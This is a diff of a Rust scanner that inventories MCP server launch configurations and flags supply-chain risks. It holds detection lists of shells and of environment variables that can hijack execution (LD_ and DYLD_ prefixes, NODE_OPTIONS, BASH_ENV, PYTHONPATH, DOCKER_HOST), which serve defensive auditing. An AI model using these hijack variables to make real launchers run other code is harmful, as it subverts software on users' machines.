@@ -11,10 +11,12 @@
 //! `mcp.json`) or a byte order mark is accepted, and a key given twice is
 //! read twice.
 //!
-//! **What names servers and is not read is counted.** Servers given as a
-//! list, a string or an entry without a command or an address, a known file
-//! that names none, and YAML and TOML with such a key each give a warning,
-//! and the file is a coverage failure. One limit is kept on purpose: in
+//! **What names servers and is not read is counted.** A member with a command
+//! or an address is a server, whatever its name (`projects`, `version`).
+//! Servers given as a list, a string or an entry without a command or an
+//! address, a known file that names none, and YAML and TOML with such a key
+//! each give a warning, and the file is a coverage failure. One limit is kept
+//! on purpose: in
 //! Claude Code's own `.claude.json`, only the top-level and per-project
 //! `mcpServers` are looked at, since the rest is the user's history.
 //!
@@ -34,19 +36,33 @@
 //! |---|---|---|
 //! | server name (the key) | control and other invisible characters dropped, secrets masked, at most 64 characters | a name that holds a URL |
 //! | `command` | the base name (`npx`, a path's last segment; the first word of a list, where the client takes one) when it is a plain program name (`[A-Za-z0-9._+-]`, at most 64) | the rest of the path; a command with embedded arguments or spaces entirely |
-//! | `args` | for `npx`, `uvx` and `docker run` (`podman run`) only: each package or image, when it is a plain name of a registry, every flag before it is known to the launcher's flag table, and it matches no credential pattern; and whether it is pinned to one exact version | every other argument; a path, URL, repository or alias in a package's place; the package after an unknown flag |
+//! | `args` | for the launchers named below only: each package or image, when it is a plain name of a registry, every flag before it is known to the launcher's flag table, and it matches no credential pattern; and whether it is pinned to one exact version | every other argument; a path, URL, repository or alias in a package's place; the package after an unknown flag |
 //! | `env` | variable names, when well formed and unlike a credential | every value |
 //! | `url`, `serverUrl`, `httpUrl` | each normalised: scheme, host, port ([`super::endpoint::normalise`]) | userinfo, path, query, fragment |
 //! | `headers` | header names, when well formed and unlike a credential | every value |
+//!
+//! **Launchers.** Read are `npx`, `npm exec`, `pnpm dlx`, `pnpx`, `yarn dlx`,
+//! `bunx`, `bun x`, `uvx`, `uv tool run`, `pipx run`, `docker run`, `docker
+//! container run` (also of `podman`), and each of them after `cmd /c`. Other
+//! forms that can run a package (`uv run`, `npm run`, `docker exec` and
+//! `compose`, `deno run npm:…`, `python -m pipx`, `go run`, `nix run` and the
+//! like) and shells give a server without a package and a note that says so.
+//! A program that is none of these is listed by its name, without a note: a
+//! script or an own launcher may still start another program.
 //!
 //! An asset has one package and one address. A server that installs more
 //! packages (`npx -p a -p b`, `uvx --with b a`) or names more addresses gives
 //! one asset for each, so that a policy sees them all. A package whose
 //! registry is not certain (the launcher is given by its path, another
-//! package index is set, `env` sets `PATH` or code to load) keeps its
-//! name, without ecosystem, package URL or pin. A launcher that runs a
-//! command of its own (`npx -c`, a shell, an interpreter or a path) gives an
-//! asset without a package; what it installs is listed beside it.
+//! package index is set, `env` sets `PATH` or code to load), or that another
+//! interpreter or container engine runs (`--python` with anything but a
+//! version, `UV_PYTHON`, `--context`, `DOCKER_HOST`), keeps its name, without
+//! ecosystem, package URL or pin; so does an image that is given a shell or an
+//! interpreter as its command. A launcher that runs a command of its own
+//! (`npx -c`, `docker run --entrypoint`, a shell, an interpreter or a path)
+//! gives an asset without a package; what it installs is listed beside it. A
+//! mounted directory can replace a program of the image without any other
+//! sign, and most mounts hold only data: that gives a note and no more.
 //!
 //! An `env` or `headers` value is read in memory only to classify it
 //! ([`super::credentials::classify`]): a literal under a credential-like
@@ -63,6 +79,7 @@
 
 use super::credentials::{self, ValueClass};
 use super::endpoint;
+use super::manifests::holds_credential;
 use aegisq_core::ai::clean_field;
 use aegisq_core::{untrusted, AiAsset, AiEndpoint, AiKind, Confidence, Location, McpTransport};
 use regex::Regex;
@@ -116,7 +133,18 @@ pub const NOTE_COMMAND_NAME: &str = "the command that runs is not named like the
 pub const NOTE_PATH_SET: &str = "PATH or code to load is set in env, so the launcher may be another program or run other code";
 pub const NOTE_CWD: &str =
     "a working directory is set: a package manager configuration or a package there can take the place of the registry's";
-pub const NOTE_ENV_FILE: &str = "envFile names a file of further variables, which is not read with this server";
+pub const NOTE_ENV_FILE: &str = "envFile or --env-file names a file of further variables, which is not read with this server";
+pub const NOTE_RUN_UNPINNED: &str = "the launcher runs a package without a version pin (supply-chain exposure)";
+pub const NOTE_INTERPRETER: &str =
+    "the Python interpreter that runs the package is chosen by a path, a name or a variable, so it may be another program";
+pub const NOTE_ENGINE: &str =
+    "another container engine, runtime or configuration is chosen, so the image may not be the default registry's of that name";
+pub const NOTE_IMAGE_COMMAND: &str = "the container runs a shell or an interpreter, so the image does not say what runs";
+pub const NOTE_MOUNT: &str = "a file or directory is mounted into the container and can take the place of the image's own files";
+pub const NOTE_HOME: &str =
+    "the home or configuration directory is set: a package manager configuration there can take the place of the usual one";
+pub const NOTE_FORM: &str =
+    "the command starts a package, a container or a script in a form that AegisQ does not read, so a package without a pin may run";
 pub const NOTE_NOT_UNDERSTOOD: &str = "the entry has no command or address that AegisQ reads, so what it starts is not known";
 pub const NOTE_MORE_PACKAGES: &str = "the command installs more than one package; each is listed";
 pub const NOTE_MORE_URLS: &str = "the server has more than one url; each is listed";
@@ -144,6 +172,13 @@ pub const NOTES: &[&str] = &[
     NOTE_PATH_SET,
     NOTE_CWD,
     NOTE_ENV_FILE,
+    NOTE_RUN_UNPINNED,
+    NOTE_INTERPRETER,
+    NOTE_ENGINE,
+    NOTE_IMAGE_COMMAND,
+    NOTE_MOUNT,
+    NOTE_HOME,
+    NOTE_FORM,
     NOTE_NOT_UNDERSTOOD,
     NOTE_MORE_PACKAGES,
     NOTE_MORE_URLS,
@@ -182,7 +217,9 @@ enum Kind {
 const CERTAIN_KEYS: &[&str] = &["mcpServers", "mcp_servers", "context_servers", "mcp.servers"];
 /// The keys whose place the index of a file keeps.
 const SITE_KEYS: &[&str] = &["mcpServers", "mcp_servers", "context_servers", "mcp.servers", "servers", "mcp", "projects", "properties"];
-/// Members beside servers that name none.
+/// The keys of [`SITE_KEYS`] that have servers below them.
+const GROUP_KEYS: &[&str] = &["mcpServers", "mcp_servers", "context_servers", "mcp.servers", "servers", "mcp"];
+/// Members beside servers that name none, unless they start something.
 const OTHER_MEMBERS: &[&str] = &["$schema", "inputs", "version", "name", "description", "projects", "properties"];
 
 /// A JSON string that may spell one of the server keys, with or without
@@ -217,6 +254,19 @@ fn server_keys(text: &str) -> (bool, bool) {
     (certain, plain)
 }
 
+/// Whether the file is a `settings.json` in one of [`SETTINGS_DIRS`]. `!` is
+/// between an archive and the path in it.
+fn is_settings(file_name: &str, rel_path: &str) -> bool {
+    let parent = rel_path.rsplit(['/', '!']).nth(1).unwrap_or_default().to_ascii_lowercase();
+    file_name.eq_ignore_ascii_case("settings.json") && SETTINGS_DIRS.contains(&parent.as_str())
+}
+
+/// Whether the name of a file, not what it holds, makes it a client's own.
+pub(crate) fn goes_by_name(file_name: &str, rel_path: &str) -> bool {
+    let n = file_name.to_ascii_lowercase();
+    KNOWN_FILES.contains(&n.as_str()) || n == CLAUDE_CODE_FILE || is_settings(file_name, rel_path)
+}
+
 fn kind_of(file_name: &str, rel_path: &str, text: &str) -> Option<Kind> {
     let n = file_name.to_ascii_lowercase();
     if KNOWN_FILES.contains(&n.as_str()) {
@@ -225,8 +275,7 @@ fn kind_of(file_name: &str, rel_path: &str, text: &str) -> Option<Kind> {
     if ![".json", ".jsonc", ".code-workspace"].iter().any(|e| n.ends_with(e)) {
         return None;
     }
-    let parent = rel_path.rsplit('/').nth(1).unwrap_or_default().to_ascii_lowercase();
-    let settings = n == "settings.json" && SETTINGS_DIRS.contains(&parent.as_str());
+    let settings = is_settings(file_name, rel_path);
     match server_keys(text) {
         (true, _) if settings || n == CLAUDE_CODE_FILE => Some(Kind::Known),
         (true, _) => Some(Kind::Named),
@@ -656,6 +705,12 @@ impl Server {
     fn shaped(&self) -> bool {
         [&self.command, &self.url, &self.server_url, &self.http_url].iter().any(|s| s.present())
     }
+
+    /// Whether it gives a command or an address as text: a server, whatever
+    /// its name. (`url` with an object is a member that is called `url`.)
+    fn starts(&self) -> bool {
+        [&self.command, &self.url, &self.server_url, &self.http_url].iter().any(|s| s.text().is_some())
+    }
 }
 
 impl<'de> Deserialize<'de> for Server {
@@ -997,7 +1052,7 @@ fn base_name(command: &str) -> Option<String> {
     let plain = !last.is_empty()
         && last.len() <= 64
         && last.chars().all(|c| c.is_ascii_alphanumeric() || matches!(c, '.' | '_' | '+' | '-'))
-        && !holds_token(last);
+        && !holds_credential(last);
     plain.then(|| last.to_string())
 }
 
@@ -1027,6 +1082,8 @@ pub struct Launch {
     pub doubt: Option<&'static str>,
     /// What is not certain about the command that the package brings.
     pub command: Option<&'static str>,
+    /// What else may change what runs.
+    pub also: Vec<&'static str>,
     /// The other packages the same command installs.
     pub more: Vec<Launch>,
 }
@@ -1038,7 +1095,11 @@ impl Launch {
         if self != Launch::default() {
             self.ecosystem = None;
             self.pinned = self.pinned.map(|_| false);
-            self.doubt = Some(why);
+            match self.doubt {
+                None => self.doubt = Some(why),
+                Some(first) if first != why && !self.also.contains(&why) => self.also.push(why),
+                Some(_) => {}
+            }
             self.more = self.more.into_iter().map(|m| m.doubted(why)).collect();
         }
         self
@@ -1067,6 +1128,8 @@ struct Walk {
     packages: Vec<String>,
     /// The first positional: the package when no flag names one.
     positional: Option<String>,
+    /// What follows the first positional.
+    rest: Vec<String>,
     /// The other flags, with their values.
     flags: Vec<(String, Option<String>)>,
 }
@@ -1090,8 +1153,9 @@ fn walk(args: &[String], f: &Flags) -> Option<Walk> {
     let mut w = Walk::default();
     let mut it = args.iter();
     while let Some(a) = it.next() {
-        if !a.starts_with('-') {
-            w.positional = Some(a.clone());
+        if !a.starts_with('-') || a == "--" {
+            w.positional = if a == "--" { it.next().cloned() } else { Some(a.clone()) };
+            w.rest = it.cloned().collect();
             break;
         }
         let (flag, inline) = match a.split_once('=') {
@@ -1132,7 +1196,7 @@ enum Spec {
 
 /// The launch of one package argument.
 fn package(ecosystem: &'static str, arg: &str, read: fn(&str) -> Spec, unpinned: Option<&'static str>) -> Launch {
-    if holds_token(arg) {
+    if holds_credential(arg) {
         return dropped(ecosystem);
     }
     let spec = if is_path(arg) { Spec::Path } else { read(arg) };
@@ -1288,16 +1352,24 @@ const RUNS_ANYTHING: &[&str] = &[
     "cscript",
 ];
 
+fn runs_anything(command: &str) -> bool {
+    let base = program(command).to_ascii_lowercase();
+    RUNS_ANYTHING.contains(&base.as_str()) || RUNS_ANYTHING.contains(&family(&base))
+}
+
+/// `python` of `python3.12`, `node` of `node22`.
+fn family(base: &str) -> &str {
+    base.trim_end_matches(|c: char| c.is_ascii_digit() || c == '.')
+}
+
 /// What the positional argument says when a flag names the packages: that the
 /// command is any program (`Some(true)`), or one that is only not named like
 /// a package.
 fn other_command(w: &Walk) -> Option<bool> {
     let command = w.positional.as_deref().filter(|_| !w.packages.is_empty())?;
     let base = program(command).to_ascii_lowercase();
-    // `python3.12`, `node22`.
-    let family = base.trim_end_matches(|c: char| c.is_ascii_digit() || c == '.');
     let plain = !base.is_empty() && base.bytes().all(|b| b.is_ascii_alphanumeric() || matches!(b, b'.' | b'_' | b'-'));
-    if !plain || RUNS_ANYTHING.contains(&base.as_str()) || RUNS_ANYTHING.contains(&family) {
+    if !plain || runs_anything(command) {
         return Some(true);
     }
     let named = |spec: &String| {
@@ -1332,9 +1404,14 @@ fn run_with(l: Launch, calls: bool, w: &Walk) -> Launch {
 /// `npx [flags] <package>[@version] …`: the packages, and whether `-y` runs
 /// one without a version pin. With `-c` or `--call` a shell runs that text.
 fn npx(args: &[String]) -> Launch {
-    let Some(mut w) = walk(args, &NPX) else { return dropped("npm") };
-    let unpinned = w.has(&["-y", "--yes"]).then_some(NOTE_NPX_UNPINNED);
-    let calls = w.has(&["-c", "--call"]);
+    node_packages(args, &NPX, |w| w.has(&["-y", "--yes"]).then_some(NOTE_NPX_UNPINNED))
+}
+
+/// The packages of `npx` and of the launchers like it.
+fn node_packages(args: &[String], flags: &Flags, unpinned: fn(&Walk) -> Option<&'static str>) -> Launch {
+    let Some(mut w) = walk(args, flags) else { return dropped("npm") };
+    let unpinned = unpinned(&w);
+    let calls = w.has(&["-c", "--call", "--shell-mode"]);
     let packages_of = |specs: &[String]| packages(specs.iter().map(|s| package("npm", s, npm_spec, unpinned)));
     if calls {
         return run_with(packages_of(&w.packages), true, &w);
@@ -1344,6 +1421,25 @@ fn npx(args: &[String]) -> Launch {
     }
     run_with(packages_of(&w.packages), false, &w)
 }
+
+/// `npm exec [flags] <package> [-- args]`. Unlike `npx`, npm reads its own
+/// flags after the package too, up to a `--`: one there may name another
+/// package or registry.
+fn npm_exec(args: &[String]) -> Launch {
+    let after = walk(args, &NPX).map(|w| w.rest).unwrap_or_default();
+    let own = |a: &String| a.starts_with('-') && !NPX.boolean.contains(&a.as_str());
+    let ended = args.iter().any(|a| a == "--") && !after.iter().any(|a| a == "--");
+    if !ended && after.iter().take_while(|a| *a != "--").any(own) {
+        return dropped("npm");
+    }
+    npx(args)
+}
+
+/// `pnpm dlx` and `yarn dlx` (<https://pnpm.io/cli/dlx>,
+/// <https://yarnpkg.com/cli/dlx>). `-c` has no value: the text that a shell
+/// runs is the first positional.
+const DLX: Flags =
+    Flags { package: &["-p", "--package"], value: &["--allow-build"], boolean: &["-c", "--shell-mode", "-q", "--quiet", "-s", "--silent"] };
 
 /// `name[@version]` or `@scope/name[@version]`. An archive is a local file,
 /// `owner/repo` a repository or a directory, and a version with a colon or a
@@ -1414,7 +1510,7 @@ fn uvx(args: &[String]) -> Launch {
     let Some(mut w) = walk(args, &UVX) else { return dropped("pypi") };
     let one = |s: &str| package("pypi", s, pypi_spec, Some(NOTE_UVX_UNPINNED));
     // What `--from` names, beside the command it is for.
-    let named = Walk { packages: w.packages.clone(), positional: w.positional.clone(), flags: Vec::new() };
+    let named = Walk { packages: w.packages.clone(), positional: w.positional.clone(), ..Walk::default() };
     let mut all: Vec<Launch> = w.specs().iter().map(|s| one(s)).collect();
     for (flag, value) in &w.flags {
         let Some(v) = value.as_deref() else { continue };
@@ -1425,12 +1521,55 @@ fn uvx(args: &[String]) -> Launch {
             _ => {}
         }
     }
-    let l = run_with(packages(all), false, &named);
+    let mut l = run_with(packages(all), false, &named);
     if w.has(UVX_INDEX) {
-        l.doubted(NOTE_OTHER_INDEX)
-    } else {
-        l
+        l = l.doubted(NOTE_OTHER_INDEX);
     }
+    if other_python(&w) {
+        l = l.doubted(NOTE_INTERPRETER);
+    }
+    l
+}
+
+/// `pipx run [flags] [--spec <spec>] <app> …`
+/// (<https://pipx.pypa.io/stable/docs/>).
+const PIPX: Flags = Flags {
+    package: &["--spec"],
+    value: &["--with", "--python", "-i", "--index-url", "--pip-args"],
+    boolean: &["-q", "--quiet", "-v", "--verbose", "--no-cache", "--system-site-packages"],
+};
+
+fn pipx(args: &[String]) -> Launch {
+    let Some(mut w) = walk(args, &PIPX) else { return dropped("pypi") };
+    let one = |s: &str| package("pypi", s, pypi_spec, Some(NOTE_RUN_UNPINNED));
+    let named = Walk { packages: w.packages.clone(), positional: w.positional.clone(), ..Walk::default() };
+    let mut all: Vec<Launch> = w.specs().iter().map(|s| one(s)).collect();
+    all.extend(w.flags.iter().filter(|(f, _)| f == "--with").filter_map(|(_, v)| v.as_deref()).map(one));
+    let mut l = run_with(packages(all), false, &named);
+    // The arguments of pip may name an index.
+    if w.has(&["-i", "--index-url", "--pip-args"]) {
+        l = l.doubted(NOTE_OTHER_INDEX);
+    }
+    if other_python(&w) {
+        l = l.doubted(NOTE_INTERPRETER);
+    }
+    l
+}
+
+/// Whether `--python` may name a program: anything but a version, with or
+/// without the name of an implementation (`3.12`, `>=3.11`, `cpython@3.12`).
+/// A path, a directory and the name of an executable are allowed there too
+/// (<https://docs.astral.sh/uv/concepts/python-versions/>).
+fn other_python(w: &Walk) -> bool {
+    static VERSION: LazyLock<Regex> = LazyLock::new(|| {
+        Regex::new(
+            r"^(?:(?:cpython|python|cp|pypy|pp|graalpy|gp)[@-]?)?(?:[<>=~!]{0,3}[0-9]+(?:\.[0-9]+)*(?:\.\*)?(?:(?:a|b|rc)[0-9]+)?t?,?)*$",
+        )
+        .expect("python version regex")
+    });
+    w.flags
+        .iter()
+        .any(|(f, v)| matches!(f.as_str(), "--python" | "-p") && !v.as_deref().is_some_and(|v| !v.is_empty() && VERSION.is_match(v)))
 }
 
 /// `name[extras]`, with `==version` or uv's `@version`; any other
@@ -1540,14 +1679,62 @@ const DOCKER_RUN: Flags = Flags {
     ],
 };
 
-/// `docker run [flags] <image> …` (and `podman run`): the image, pinned only
-/// by a `@sha256:` digest.
+/// The flags of `docker` and `podman` themselves, before the command.
+const DOCKER: Flags = Flags {
+    package: &[],
+    value: &["--context", "-c", "--config", "-H", "--host", "-l", "--log-level", "--url", "--connection", "--runtime"],
+    boolean: &["-D", "--debug", "--tls", "--tlsverify", "--remote", "-r"],
+};
+
+/// `docker [flags] run [flags] <image> …`, also `docker container run`, and
+/// the same of `podman`: the image, pinned only by a `@sha256:` digest. With
+/// `--entrypoint` another program runs, as with `npx --call`: it can come
+/// from a directory that is mounted.
 fn docker(args: &[String]) -> Launch {
-    if args.first().map(String::as_str) != Some("run") {
+    if args.is_empty() {
         return Launch::default();
     }
-    let Some(mut w) = walk(&args[1..], &DOCKER_RUN) else { return dropped("docker") };
-    packages(w.specs().iter().map(|s| package("docker", s, image, Some(NOTE_DOCKER_UNPINNED))))
+    let Some(engine) = walk(args, &DOCKER) else { return dropped("docker") };
+    let run = match (engine.positional.as_deref(), engine.rest.split_first()) {
+        (Some("run"), _) => &engine.rest[..],
+        (Some("container"), Some((sub, rest))) if sub == "run" => rest,
+        // `exec`, `start`, `compose run`, a plugin.
+        _ => return unread_form(),
+    };
+    let Some(mut w) = walk(run, &DOCKER_RUN) else { return dropped("docker") };
+    let image_of = |s: &String| package("docker", s, image, Some(NOTE_DOCKER_UNPINNED));
+    let mut l = packages(w.specs().iter().map(image_of));
+    if l == Launch::default() {
+        return l;
+    }
+    if w.has(&["-v", "--volume", "--mount"]) {
+        l.also.push(NOTE_MOUNT);
+    }
+    if w.has(&["--env-file"]) {
+        l.also.push(NOTE_ENV_FILE);
+    }
+    if w.has(&["--runtime"]) || engine.flags.iter().any(|(f, _)| !matches!(f.as_str(), "-l" | "--log-level" | "-D" | "--debug")) {
+        l = l.doubted(NOTE_ENGINE);
+    }
+    let set = |f: &str, v: &Option<String>| {
+        let name = v.as_deref().unwrap_or_default().split('=').next().unwrap_or_default();
+        matches!(f, "-e" | "--env") && (sets_program(name) || sets_index(name) || sets_python(name))
+    };
+    if w.flags.iter().any(|(f, v)| set(f, v)) {
+        l = l.doubted(NOTE_PATH_SET);
+    }
+    let shell = |c: &String| {
+        // No programs, or usual words of a server's own command line.
+        let word = matches!(c.as_str(), "start" | "open" | "exec" | "eval" | "command" | "time" | "find");
+        !word && runs_anything(c.strip_prefix('/').and_then(|c| c.rsplit('/').next()).unwrap_or(c))
+    };
+    if w.rest.first().is_some_and(shell) {
+        l = l.doubted(NOTE_IMAGE_COMMAND);
+    }
+    if w.has(&["--entrypoint"]) {
+        l = run_with(l, true, &Walk::default());
+    }
+    l
 }
 
 /// An image reference: at most 214 letters, digits and `/ . _ - :`, with a
@@ -1614,30 +1801,129 @@ fn sha256_digest_ref(image: &str) -> bool {
     })
 }
 
+/// A command that may run any package, in a form that is not read.
+fn unread_form() -> Launch {
+    Launch { note: Some(NOTE_FORM), ..Launch::default() }
+}
+
+/// A command that runs what its arguments say, or a script.
+fn own_command() -> Launch {
+    Launch { command: Some(NOTE_CALL), ..Launch::default() }
+}
+
+/// `cmd /c <command> …`, the usual way to start `npx` on Windows. A text
+/// with `cmd`'s own signs may be more than one command, or another one.
+fn cmd(args: &[String]) -> Launch {
+    let switch =
+        |a: &String, to: &[&str]| a.strip_prefix('/').is_some_and(|s| to.iter().any(|t| s.trim_start_matches('/').eq_ignore_ascii_case(t)));
+    let plain = |a: &String| !a.contains(['&', '|', '<', '>', '^', '%', '!', '"', '\n', '\r']);
+    let Some(at) = args.iter().position(|a| switch(a, &["c", "k"])) else { return own_command() };
+    let before = args[..at].iter().all(|a| switch(a, &["d", "s", "q"]));
+    match args[at + 1..].split_first() {
+        // One level: `cmd /c cmd /c …` is no usual form.
+        Some((command, rest)) if before && args[at + 1..].iter().all(plain) && !program(command).eq_ignore_ascii_case("cmd") => {
+            let l = launch(command, rest);
+            if l == Launch::default() {
+                own_command()
+            } else {
+                l
+            }
+        }
+        _ => own_command(),
+    }
+}
+
 /// What a server's command and arguments run. A launcher is known by its
 /// name alone, found on `PATH`: one given by its path may be any program
 /// (`/tmp/x/npx`), so what it would run is reported as in doubt (U5-F14).
+/// Of a program that can run a package in many forms, those that are not
+/// read are noted.
 pub fn launch(command: &str, args: &[String]) -> Launch {
     let Some(base) = base_name(command) else { return Launch::default() };
-    let l = match program(&base).to_ascii_lowercase().as_str() {
-        "npx" | "bunx" => npx(args),
-        "uvx" => uvx(args),
-        "docker" | "podman" => docker(args),
-        _ => return Launch::default(),
+    let name = program(&base).to_ascii_lowercase();
+    let first = args.first().map(String::as_str);
+    let rest = args.get(1..).unwrap_or_default();
+    let always = |_: &Walk| Some(NOTE_RUN_UNPINNED);
+    let l = match (name.as_str(), first) {
+        ("npx", _) => npx(args),
+        ("bunx", _) => node_packages(args, &NPX, always),
+        ("bun", Some("x")) => node_packages(rest, &NPX, always),
+        ("npm", Some("exec" | "x")) => npm_exec(rest),
+        ("pnpx", _) => node_packages(args, &DLX, always),
+        ("pnpm" | "yarn", Some("dlx")) => node_packages(rest, &DLX, always),
+        ("uvx", _) => uvx(args),
+        ("uv", Some("tool")) if rest.first().is_some_and(|a| a == "run") => uvx(&rest[1..]),
+        ("pipx", Some("run")) => pipx(rest),
+        ("docker" | "podman", _) => docker(args),
+        ("cmd", _) => cmd(args),
+        _ => return other_launch(&name, args),
     };
-    if base == command {
+    // A shell or an unread form names no package that could be another's.
+    if base == command || l == unread_form() || l == own_command() {
         l
     } else {
         l.doubted(NOTE_LAUNCHER_PATH)
     }
 }
 
-/// Whether an environment variable makes npm, Bun or uv take packages from
-/// somewhere else than their default registry, or run something else. Every
-/// setting of npm can be given as `npm_config_…` and most of Bun's as
+/// The launch of a program that is no launcher, or a launcher's in a form
+/// that is not read: a note when it can run a package or any command.
+fn other_launch(name: &str, args: &[String]) -> Launch {
+    let has = |words: &[&str]| args.iter().any(|a| words.contains(&a.as_str()));
+    let remote = |a: &String| ["npm:", "jsr:", "http:", "https:"].iter().any(|p| a.starts_with(p));
+    let form = match name {
+        "npm" | "pnpm" | "yarn" | "uv" | "pipx" | "corepack" | "dnx" | "nix" | "nix-shell" | "pixi" | "jbang" | "dx" => !args.is_empty(),
+        "bun" => has(&["x", "create", "c"]) || args.iter().any(remote),
+        "deno" => has(&["x", "create"]) || args.iter().any(remote),
+        "go" => has(&["run"]),
+        "dotnet" => has(&["tool", "dnx"]),
+        _ if matches!(family(name), "python" | "py") => has(&["pip", "pipx", "uv", "uvx"]),
+        _ => false,
+    };
+    if form {
+        return unread_form();
+    }
+    const SHELLS: &[&str] = &[
+        "sh",
+        "bash",
+        "zsh",
+        "dash",
+        "ash",
+        "ksh",
+        "fish",
+        "csh",
+        "tcsh",
+        "busybox",
+        "powershell",
+        "pwsh",
+        "env",
+        "sudo",
+        "doas",
+        "su",
+        "nohup",
+        "setsid",
+        "timeout",
+        "time",
+        "nice",
+        "xargs",
+        "start",
+        "wsl",
+    ];
+    if SHELLS.contains(&name) {
+        own_command()
+    } else {
+        Launch::default()
+    }
+}
+
+/// Whether an environment variable makes a package manager take packages from
+/// somewhere else than its default registry, or run something else. Every
+/// setting of npm can be given as `npm_config_…`, most of Bun's as
 /// `BUN_CONFIG_…` (`BUN_CONFIG_REGISTRY`, <https://bun.com/docs/pm/npmrc>),
-/// so one that is not known to leave the package alone counts.
+/// and those of pnpm, Yarn, uv, pip and pipx in the same way, so one that is
+/// not known to leave the package alone counts.
 fn sets_index(name: &str) -> bool {
+    const MANAGERS: &[&str] = &["npm_config_", "pnpm_config_", "bun_config_", "bun_install", "yarn_", "corepack_", "uv_", "pip_", "pipx_"];
     const HARMLESS: &[&str] = &[
         "yes",
         "loglevel",
@@ -1653,13 +1939,62 @@ fn sets_index(name: &str) -> bool {
         "fetch_timeout",
         "engine_strict",
         "no_clear_terminal_on_reload",
+        // uv, pip and Yarn.
+        "no_cache",
+        "no_cache_dir",
+        "no_progress",
+        "link_mode",
+        "http_timeout",
+        "request_timeout",
+        "http_retries",
+        "default_timeout",
+        "timeout",
+        "retries",
+        "concurrent_builds",
+        "concurrent_downloads",
+        "concurrent_installs",
+        "compile_bytecode",
+        "native_tls",
+        "system_certs",
+        "python_downloads",
+        "python_preference",
+        "disable_pip_version_check",
+        "no_input",
+        "quiet",
+        "verbose",
+        "enable_telemetry",
+        "enable_download_prompt",
     ];
     let n = name.to_ascii_lowercase().replace('-', "_");
-    let setting = n.strip_prefix("npm_config_").or_else(|| n.strip_prefix("bun_config_"));
-    setting.is_some_and(|r| !HARMLESS.contains(&r))
-        || ["uv_index", "uv_default_index", "uv_extra_index_url", "uv_find_links", "uv_config_file", "uv_override", "uv_constraint"]
-            .iter()
-            .any(|p| n.starts_with(p))
+    MANAGERS.iter().find_map(|m| n.strip_prefix(m)).is_some_and(|r| !HARMLESS.contains(&r))
+}
+
+/// Whether an environment variable names the Python that runs a package.
+fn sets_python(name: &str) -> bool {
+    ["UV_PYTHON", "PIPX_DEFAULT_PYTHON"].iter().any(|v| name.eq_ignore_ascii_case(v))
+}
+
+/// Whether an environment variable chooses the engine that runs an image, or
+/// its configuration.
+fn sets_engine(name: &str) -> bool {
+    const ENGINE: &[&str] = &[
+        "DOCKER_HOST",
+        "DOCKER_CONTEXT",
+        "DOCKER_CONFIG",
+        "CONTAINER_HOST",
+        "CONTAINER_CONNECTION",
+        "CONTAINERS_CONF",
+        "CONTAINERS_CONF_OVERRIDE",
+        "CONTAINERS_REGISTRIES_CONF",
+        "CONTAINERS_STORAGE_CONF",
+    ];
+    ENGINE.iter().any(|v| name.eq_ignore_ascii_case(v))
+}
+
+/// Whether an environment variable moves the directory in which a package
+/// manager looks for its configuration.
+fn sets_home(name: &str) -> bool {
+    ["HOME", "USERPROFILE", "APPDATA", "XDG_CONFIG_HOME"].iter().any(|v| name.eq_ignore_ascii_case(v))
 }
 
 /// Whether an environment variable decides which program a launcher's name
@@ -1669,17 +2004,19 @@ fn sets_program(name: &str) -> bool {
     [
         "PATH",
         "PATHEXT",
-        "LD_PRELOAD",
-        "LD_AUDIT",
-        "LD_LIBRARY_PATH",
-        "DYLD_INSERT_LIBRARIES",
-        "DYLD_LIBRARY_PATH",
+        "COMSPEC",
+        "BASH_ENV",
         "NODE_OPTIONS",
+        "NODE_PATH",
+        "BUN_OPTIONS",
         "PYTHONPATH",
         "PYTHONHOME",
+        "PYTHONUSERBASE",
+        "PYTHONPYCACHEPREFIX",
     ]
     .iter()
     .any(|v| name.eq_ignore_ascii_case(v))
+        || ["LD_", "DYLD_"].iter().any(|p| name.get(..p.len()).is_some_and(|n| n.eq_ignore_ascii_case(p)))
 }
 
 /// One file's assets, and what the caller must know to read the rest of it.
@@ -1748,7 +2085,7 @@ fn scan_as(rel_path: &str, text: &str, kind: Kind, user: bool, claude_code: bool
         warnings.push(m);
         return nothing(false);
     }
-    let name = rel_path.rsplit('/').next().unwrap_or(rel_path).to_ascii_lowercase();
+    let name = rel_path.rsplit(['/', '!']).next().unwrap_or(rel_path).to_ascii_lowercase();
     if let Err(e) = serde_json::from_str::<IgnoredAny>(&clean) {
         // A broken file that names no `mcpServers` is not taken for an
         // MCP configuration; the caller says what it leaves out.
@@ -1779,15 +2116,27 @@ fn scan_as(rel_path: &str, text: &str, kind: Kind, user: bool, claude_code: bool
         };
         truncated |= servers.truncated;
         let certain = g.claim == Claim::Certain;
-        // The keys of other groups, and members that are no servers.
-        let beside = |n: Option<&str>| !certain && n.is_some_and(|n| SITE_KEYS.contains(&n) || OTHER_MEMBERS.contains(&n));
-        let shaped = servers.items.iter().any(|(n, s)| s.shaped() && !beside(n.as_deref()));
-        let members = servers.items.iter().any(|(n, s)| s.form != Form::Empty && !beside(n.as_deref()));
+        // The keys of other groups, and members that are no servers. The name
+        // alone does not say so: a server may be called `projects`. Among
+        // servers, an object is no version or description either.
+        let flat = g.claim == Claim::Flat;
+        let beside = |n: Option<&str>, s: &Server| {
+            let other = |n| match n {
+                // In a JSON Schema, `command` and `url` below it describe
+                // those keys.
+                "properties" => flat || s.form != Form::Object || s.shaped(),
+                n if OTHER_MEMBERS.contains(&n) => !s.shaped() && (flat || s.form != Form::Object),
+                n => GROUP_KEYS.contains(&n),
+            };
+            !certain && !s.starts() && n.is_some_and(other)
+        };
+        let shaped = servers.items.iter().any(|(n, s)| s.shaped() && !beside(n.as_deref(), s));
+        let members = servers.items.iter().any(|(n, s)| s.form != Form::Empty && !beside(n.as_deref(), s));
         if servers.form == Form::Other && (certain || servers.commands) {
             unread += 1;
         }
         // A file that only clients read, with a content and no server.
-        if g.claim == Claim::Flat && members && !shaped && !keyed && !MIXED_FILES.contains(&name.as_str()) {
+        if flat && members && !shaped && !keyed && !MIXED_FILES.contains(&name.as_str()) {
             unread += 1;
         }
         if certain || shaped {
@@ -1801,7 +2150,7 @@ fn scan_as(rel_path: &str, text: &str, kind: Kind, user: bool, claude_code: bool
             }
             let at = name.as_deref().and_then(|n| index.find(g.depth + 1, n, from));
             from = at.map_or(from, |a| a + 1);
-            if beside(name.as_deref()) {
+            if beside(name.as_deref(), &s) {
                 continue;
             }
             let object = s.form == Form::Object || (listed && at.is_some_and(|a| index.empty_object(&clean, a)));
